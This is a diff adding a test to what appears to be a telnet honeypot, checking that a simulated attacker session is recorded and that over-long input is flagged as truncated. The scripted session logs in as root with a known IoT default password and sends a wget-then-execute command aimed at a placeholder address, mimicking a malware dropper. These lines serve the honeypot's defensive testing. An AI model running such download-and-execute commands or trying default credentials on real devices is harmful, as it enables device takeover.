@@ -217,3 +217,16 @@ def test_telnet_options_fingerprint():
     from flensburg.shell import telnet_options
     assert telnet_options(b"\xff\xfe\x01\xff\xfd\x18root") == ["fe01", "fd18"]
     assert telnet_options(b"root\r\n") == []
+
+
+def test_truncated_says_whether_something_is_missing():
+    def session(line, **cfg):
+        script = [("login: ", "root\r\n"), ("Password: ", "xc3511\r\n"), ("# ", line + "\r\n"),
+                  ("# ", "exit\r\n")]
+        return run_shell(ShellConfig(**cfg), script)[0]["detail"]
+
+    line = "wget http://192.0.2.9/" + "a" * 3000 + "; ./i"
+    d = session(line)
+    assert d["commands"][0] == line and d["truncated"] is False
+    assert session("echo " + "b" * 5000)["truncated"] is True  # longer than a terminal's line
+    assert session("echo " + "b" * 2000, max_input_bytes=1024)["truncated"] is True
